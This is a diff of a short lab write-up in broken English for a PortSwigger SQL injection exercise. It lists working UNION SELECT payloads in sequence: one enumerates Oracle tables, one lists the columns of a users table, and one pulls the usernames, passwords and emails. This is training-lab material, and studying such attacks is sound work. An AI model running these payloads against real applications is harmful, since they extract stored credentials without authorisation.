@@ -1,9 +1,17 @@
-Gifts'UNION+SELECT+table_name,null+FROM+all_tables--
+Hello everybody , wwe are in the room number 6 of protswigger labbs of the sql injections : 
 
+let's start : first i'm tryed to get all schema tables with : Gifts'UNION+SELECT+table_name,null+FROM+all_tables-- ;
 
-Gifts'+UNION+SELECT+column_name,NULL+FROM+all_tab_columns+WHERE+table_name='USERS_RZBXAZ'-- 
+secondly i'm sure the table that is contain the login informatons of users is  : USERS_RZBXAZ ; 
 
+Gifts'+UNION+SELECT+column_name,NULL+FROM+all_tab_columns+WHERE+table_name='USERS_RZBXAZ'-- ; 
+
+i have chose the columns from the table specified 
 
 Gifts'UNION+SELECT+EMAIL,PASSWORD_TZGTUE,USERNAME_VOGIXC,null+FROM+USERS_RZBXAZ--
 
+and finally i have select the values : 
 Gifts'UNION+SELECT+PASSWORD_TZGTUE,USERNAME_VOGIXC+FROM+USERS_RZBXAZ--
+
+
+tankyou every body .
